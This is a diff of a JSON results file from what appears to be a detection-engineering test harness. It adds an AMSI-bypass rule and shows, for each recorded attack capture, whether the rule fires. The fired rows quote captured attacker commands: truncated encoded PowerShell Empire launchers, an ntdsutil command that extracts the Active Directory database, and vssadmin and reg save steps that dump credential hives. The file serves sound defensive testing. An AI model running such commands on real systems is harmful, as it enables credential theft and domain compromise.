@@ -1,5 +1,5 @@
 {
- "run_utc": "2026-12-12 12:03 UTC",
+ "run_utc": "2026-12-12 13:10 UTC",
  "engine": "Kustainer (Azure Data Explorer emulator)",
  "captures": {
   "cmd_bitsadmin_download_psh_script": {
@@ -141,6 +141,16 @@
   }
  },
  "detections": {
+  "amsi_bypass_runtime_tampering": {
+   "rule": "AMSI_Bypass_Runtime_Tampering_V4.kql",
+   "tactic": "defense_evasion",
+   "own": [
+    "empire_launcher_sct_regsvr32",
+    "empire_launcher_vbs",
+    "empire_psexec_dcerpc_tcp_svcctl",
+    "empire_wmi_dcerpc_wmi_IWbemServices_ExecMethod"
+   ]
+  },
   "ingress_tool_transfer_native": {
    "rule": "Ingress_Tool_Transfer_Native_LOLBins_V2.kql",
    "tactic": "command_and_control",
@@ -238,6 +248,262 @@
   }
  },
  "cells": [
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "cmd_bitsadmin_download_psh_script",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "cmd_dumping_ntds_dit_file_ntdsutil",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "cmd_dumping_ntds_dit_file_volume_shadow_copy",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "cmd_psexec_lsa_secrets_dump",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "covenant_sharpsc_create_dcerpc_smb_svcctl",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "nodata",
+   "rows": 0
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "covenant_wmi_remote_event_subscription_ActiveScriptEventConsumers",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_launcher_sct_regsvr32",
+   "own": true,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAHIAcwBJAG8ATgBUAGEAQgBMAGUALgBQAFMAVgBFAFIAUwBJAE8AbgAuAE0AQQBKAG8AUgAgAC0ARwBlACAAMwApAHsAJAA1ADcAYQBmADAAPQBbAHIAZQB",
+     "why": "ACTION: Triage WORKSTATION5.mordor.local (AMSI_Reflection_Field_Tamper, Score: 155). WHY: encoded, dynamic exec, string mutation, parent regsvr32.exe, hidden window, . PIVOT: Inspect DeviceName='WORKSTATION5.mordor.local",
+     "by": "regsvr32.exe",
+     "score": "155"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_launcher_vbs",
+   "own": true,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADgANgA2AD0AWwByAEUARgB",
+     "why": "ACTION: Triage WORKSTATION5.theshire.local (AMSI_Reflection_Field_Tamper, Score: 155). WHY: encoded, dynamic exec, string mutation, parent wscript.exe, hidden window, . PIVOT: Inspect DeviceName='WORKSTATION5.theshire.lo",
+     "by": "wscript.exe",
+     "score": "155"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_ninjacopy_dumping_ntds_dit_file",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBlAHIAcwBpAG8AbgBUAGEAYgBsAGUALgBQAFMAVgBlAHIAcwBpAG8AbgAuAE0AYQBqAG8AcgAgAC0AZwBlACAAMwApAHsAJABSAGUAZgA9AFsAUgBlAGYAXQAuAEEAcwBzAGUAbQBiAGwAeQAuAEcAZQB0AFQAeQBwAGUAKAAn",
+     "why": "ACTION: Triage DC01.pandalab.com (AMSI_Reflection_Field_Tamper, Score: 140). WHY: encoded, dynamic exec, string mutation, , hidden window, . PIVOT: Inspect DeviceName='DC01.pandalab.com' and AccountName='Administrator' a",
+     "by": "launcher.exe",
+     "score": "140"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_psexec_dcerpc_tcp_svcctl",
+   "own": true,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0A",
+     "why": "ACTION: Triage WORKSTATION6.theshire.local (AMSI_Reflection_Field_Tamper, Score: 155). WHY: encoded, dynamic exec, string mutation, parent cmd.exe, hidden window, . PIVOT: Inspect DeviceName='WORKSTATION6.theshire.local'",
+     "by": "cmd.exe",
+     "score": "155"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_schtasks_creation_execution_elevated_user",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_schtasks_creation_standard_user",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_shell_reg_dump_sam",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_smbexec_dcerpc_smb_svcctl",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell  -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAFIAcwBpAG8ATgBUAGEAQgBMAEUALgBQAFMAVgBFAHIAcwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAEUAZgBdAC4A",
+     "why": "ACTION: Triage WORKSTATION6.theshire.local (AMSI_Reflection_Field_Tamper, Score: 155). WHY: encoded, dynamic exec, string mutation, parent cmd.exe, hidden window, . PIVOT: Inspect DeviceName='WORKSTATION6.theshire.local'",
+     "by": "cmd.exe",
+     "score": "155"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_uac_shellapi_fodhelper",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoP -NonI -W Hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8AbgBUAEEAQgBsAEUALgBQAFMAVgBFAFIAUwBpAG8ATgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAG",
+     "why": "ACTION: Triage WORKSTATION5.theshire.local (AMSI_Reflection_Field_Tamper, Score: 140). WHY: encoded, dynamic exec, string mutation, , hidden window, . PIVOT: Inspect DeviceName='WORKSTATION5.theshire.local' and AccountNa",
+     "by": "powershell.exe",
+     "score": "140"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_wdigest_downgrade",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "nodata",
+   "rows": 0
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "empire_wmi_dcerpc_wmi_IWbemServices_ExecMethod",
+   "own": true,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "fires",
+   "rows": 1,
+   "sample": [
+    {
+     "what": "C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0AL",
+     "why": "ACTION: Triage WORKSTATION6.theshire.local (AMSI_Reflection_Field_Tamper, Score: 155). WHY: encoded, dynamic exec, string mutation, parent wmiprvse.exe, hidden window, . PIVOT: Inspect DeviceName='WORKSTATION6.theshire.l",
+     "by": "WmiPrvSE.exe",
+     "score": "155"
+    }
+   ]
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "psh_lsass_memory_dump_comsvcs",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
+  {
+   "detection": "amsi_bypass_runtime_tampering",
+   "capture": "schtask_create",
+   "own": false,
+   "tables": [
+    "DeviceProcessEvents"
+   ],
+   "status": "silent",
+   "rows": 0,
+   "sample": []
+  },
   {
    "detection": "ingress_tool_transfer_native",
    "capture": "cmd_bitsadmin_download_psh_script",
@@ -984,7 +1250,7 @@
    "rows": 1,
    "sample": [
     {
-     "what": "['FileCreated: C:\\\\Windows\\\\Temp\\\\ntds_T1003\\\\Active Directory\\\\ntds.dit', 'FileCreated: C:\\\\Windows\\\\Temp\\\\ntds_T1003\\\\registry\\\\SYSTEM', 'FileCreated: C:\\\\Windows\\\\Temp\\\\ntds_T1003\\\\registry\\\\SECURITY', 'ntdsutil  \"ac ",
+     "what": "['ntdsutil  \"ac i ntds\" \"ifm\" \"create full c:\\\\windows\\\\temp\\\\ntds_t1003\" q q', 'FileCreated: C:\\\\Windows\\\\Temp\\\\ntds_T1003\\\\Active Directory\\\\ntds.dit', 'FileCreated: C:\\\\Windows\\\\Temp\\\\ntds_T1003\\\\registry\\\\SYSTEM', 'F",
      "why": "CRITICAL: ntdsutil.exe used to Create Full Media (IFM). Active Directory DB extracted. Trigger AD Compromise Plan.",
      "score": "170"
     }
@@ -1003,7 +1269,7 @@
    "rows": 1,
    "sample": [
     {
-     "what": "['FileCreated: C:\\\\Windows\\\\Temp\\\\ntds.dit', 'vssadmin.exe  create shadow /for=c:', 'reg  save hklm\\\\system c:\\\\windows\\\\temp\\\\system_hive']",
+     "what": "['vssadmin.exe  create shadow /for=c:', 'reg  save hklm\\\\system c:\\\\windows\\\\temp\\\\system_hive', 'FileCreated: C:\\\\Windows\\\\Temp\\\\ntds.dit']",
      "why": "CRITICAL: Volume Shadow Copy created AND ntds.dit accessed. Precursor to offline hash cracking.",
      "score": "150"
     }
